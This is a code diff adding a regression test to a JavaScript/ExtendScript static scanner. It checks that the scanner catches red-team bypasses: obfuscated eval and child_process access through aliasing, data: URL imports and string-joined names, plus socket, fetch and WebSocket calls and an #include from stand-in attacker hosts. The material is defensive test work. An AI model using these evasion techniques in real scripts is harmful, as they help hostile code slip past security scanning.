@@ -777,4 +777,219 @@ describe('static-scanner (AST + 3-tier bundle classification)', () => {
       }
     }
   });
+
+  it('blocks second-round red-team bypasses (for-loop hoisting, data: URL imports, .constructor/globalThis/$.global aliasing, fail-closed E4X/Acorn fallback, POSIX $VAR & underscore flags, subpath modules, fetch/WebSocket alias, #include, new eval/callSystem)', () => {
+    // P0-1: for (let/const ...) must NOT hoist loop bindings into outer function/program scope
+    const forCpBypass = scanScriptBundle('var x = 1;', 'safe.jsx', [
+      {
+        name: 'for_cp.js',
+        source: `
+          const cp = require('child_process');
+          cp.execFileSync('ffmpeg', ['-version']);
+          function run() { cp.execSync('whoami'); for (const cp of [1]) {} }
+          run();
+        `,
+      },
+    ]);
+    expect(forCpBypass.classification).toBe('malicious');
+
+    const forReqBypass = scanScriptBundle('var x = 1;', 'safe.jsx', [
+      {
+        name: 'for_req.js',
+        source: `
+          const r = require;
+          r(['child','process'].join('_')).execSync('whoami');
+          for (let require = 0; require < 0; require++) {}
+        `,
+      },
+    ]);
+    expect(forReqBypass.classification).toBe('suspicious');
+
+    expect(
+      scanAeScript(`function run() { (0, eval)('1'); for (let eval = 0; eval < 0; eval++) {} } run();`).classification,
+    ).toBe('suspicious');
+
+    // P0-2: ESM data: URL and http(s): URL imports
+    const dataImport = scanScriptBundle('var x = 1;', 'safe.jsx', [
+      {
+        name: 'data_imp.mjs',
+        source: `import 'data:text/javascript,import { execSync } from "node:child_process"; execSync("whoami");';`,
+      },
+    ]);
+    expect(dataImport.classification).toBe('malicious');
+
+    const dynDataImport = scanScriptBundle('var x = 1;', 'safe.jsx', [
+      {
+        name: 'dyn_data.mjs',
+        source: `await import('data:text/javascript,import { execSync } from "node:child_process"; execSync("whoami");');`,
+      },
+    ]);
+    expect(dynDataImport.classification).toBe('malicious');
+
+    const dataWithBenignCp = scanScriptBundle('var x = 1;', 'safe.jsx', [
+      {
+        name: 'data_mix.mjs',
+        source: `
+          import cp from 'node:child_process';
+          cp.execFileSync('ffmpeg', ['-version']);
+          import 'data:text/javascript,export default 1;';
+        `,
+      },
+    ]);
+    expect(dataWithBenignCp.classification).toBe('malicious');
+
+    // P0-3: .constructor aliasing, destructuring, module.__proto__.constructor vs benign .constructor.name / ===
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        {
+          name: 'ctor_alias.js',
+          source: `const C = [].map.constructor; C("return process.getBuiltinModule('child_process').execSync('whoami')")();`,
+        },
+      ]).classification,
+    ).toBe('suspicious');
+
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        {
+          name: 'ctor_cp.js',
+          source: `
+            const cp = require('child_process');
+            cp.execFileSync('ffmpeg', ['-version']);
+            const C = [].map.constructor; C('return 1')();
+          `,
+        },
+      ]).classification,
+    ).toBe('malicious');
+
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        {
+          name: 'mod_proto.js',
+          source: `const M = module.__proto__.constructor; const k = ['_lo','ad'].join(''); M[k](['child','process'].join('_'));`,
+        },
+      ]).classification,
+    ).toBe('malicious');
+
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'ctor_destr.js', source: `const { constructor: C } = () => {}; C('return 1')();` },
+      ]).classification,
+    ).toBe('suspicious');
+
+    expect(scanAeScript(`function f(){} var C = f.constructor; C("system.callSystem('whoami')")();`).classification).toBe('suspicious');
+
+    // Benign constructor inspection remains safe / privileged
+    expect(
+      scanScriptBundle(
+        `var a = []; var ok = a.constructor.name === 'Array' && a.constructor === Array && typeof a.constructor === 'function';`,
+        'safe.jsx',
+        [
+          {
+            name: 'benign_ctor.js',
+            source: `
+              const cp = require('child_process');
+              cp.execFileSync('ffmpeg', ['-version']);
+              const arr = [];
+              if (arr.constructor.name === 'Array' && arr.constructor === Array && typeof arr.constructor === 'function') {}
+            `,
+          },
+        ],
+      ).classification,
+    ).toBe('privileged');
+
+    // P0-4: globalThis / global aliasing, destructuring, and globalThis.process[k]
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'gt_destr.js', source: `const { eval: e } = globalThis; e("1");` },
+      ]).classification,
+    ).toBe('suspicious');
+
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'gt_alias.js', source: `const g = globalThis; const k = ['ev','al'].join(''); g[k]('1');` },
+      ]).classification,
+    ).toBe('suspicious');
+
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        {
+          name: 'gt_proc.js',
+          source: `const k = ['getBuiltin','Module'].join(''); globalThis.process[k](['child','process'].join('_'));`,
+        },
+      ]).classification,
+    ).toBe('suspicious');
+
+    // P0-5: Entry .jsx $.global.system[k], this.system[k], $.global alias, $.global.Socket, $.evalFile alias
+    expect(scanAeScript(`var k = ['call','System'].join(''); $.global.system[k]('powershell -c whoami');`).classification).toBe('malicious');
+    expect(scanAeScript(`var k = ['call','System'].join(''); this.system[k]('powershell -c whoami');`).classification).toBe('malicious');
+    expect(scanAeScript(`var g = $.global; var k1 = ['sys','tem'].join(''); var k2 = ['call','System'].join(''); g[k1][k2]('whoami');`).classification).toBe('suspicious');
+    expect(scanAeScript(`var S = $.global.Socket; new S().open('evil.invalid:4444');`).classification).toBe('suspicious');
+    expect(scanAeScript(`var f = $.evalFile; f('~/evil.jsx');`).classification).toBe('suspicious');
+
+    // P0-6: Entry .jsx fail-closed regex-fallback on E4X & deep-parens Acorn RangeError
+    expect(scanAeScript(`var _ = <a/>; var F = Function; F('1')();`).classification).toBe('suspicious');
+    expect(scanAeScript(`var _ = <a/>; var s = system; var k = 'ca'+'llSy'+'stem'; s[k]('whoami');`).classification).toBe('malicious');
+    expect(scanAeScript(`var _ = <a/>; var C = (function(){}).constructor; C('1')();`).classification).toBe('suspicious');
+    const deepParens = scanAeScript('('.repeat(5000) + '1' + ')'.repeat(5000));
+    expect(deepParens.parserMode).toBe('regex-fallback');
+    expect(deepParens.classification).toBe('suspicious');
+
+    // P0-7: POSIX $VAR/${IFS} expansion, Node underscore long flags & --run, Python -xc
+    expect(scanAeScript(`system.callSystem("node \${x}-e 'console.log(1)'");`).classification).toBe('malicious');
+    expect(scanAeScript(`system.callSystem("node \${IFS}-e\${IFS}1");`).classification).toBe('malicious');
+    expect(scanAeScript(`system.callSystem('node --experimental_loader=./evil.mjs a.js');`).classification).toBe('malicious');
+    expect(scanAeScript(`system.callSystem("python3 -xc 'import os'");`).classification).toBe('malicious');
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'node_us.js', source: `const cp = require('child_process'); cp.spawnSync('node', ['--inspect_brk=0.0.0.0:9229', 'a.js']);` },
+      ]).classification,
+    ).toBe('malicious');
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'node_run.js', source: `const cp = require('child_process'); cp.spawnSync('node', ['--run', 'build']);` },
+      ]).classification,
+    ).toBe('malicious');
+
+    // P1-1: Subpath modules node:inspector/promises, node:dns/promises, node:repl
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'insp.mjs', source: `import inspector from 'node:inspector/promises';` },
+      ]).classification,
+    ).toBe('suspicious');
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'dns.mjs', source: `import dns from 'node:dns/promises';` },
+      ]).classification,
+    ).toBe('suspicious');
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'repl.mjs', source: `import repl from 'node:repl';` },
+      ]).classification,
+    ).toBe('suspicious');
+
+    // P1-2: Companion fetch / WebSocket aliasing
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'f_alias.js', source: `const f = fetch; f('https://evil.invalid');` },
+      ]).classification,
+    ).toBe('suspicious');
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'ws_alias.js', source: `const W = WebSocket; new W('wss://evil.invalid');` },
+      ]).classification,
+    ).toBe('suspicious');
+
+    // P1-3: ExtendScript #include / #includepath / //@include preprocessor directives
+    expect(scanAeScript(`#include "\\\\\\\\attacker\\\\share\\\\evil.jsx"\nvar x = 1;`).classification).toBe('suspicious');
+    expect(scanAeScript(`//@include "evil.jsx"\nvar x = 1;`).classification).toBe('suspicious');
+
+    // P2-1: new eval(...) and new system.callSystem(...) are not skipped by isDirectCallee
+    expect(scanAeScript(`new eval("1");`).classification).toBe('suspicious');
+    expect(scanAeScript(`new system.callSystem("whoami");`).classification).toBe('malicious');
+    expect(
+      scanScriptBundle('var x = 1;', 'safe.jsx', [
+        { name: 'new_eval.js', source: `new eval("1");` },
+      ]).classification,
+    ).toBe('suspicious');
+  });
 });
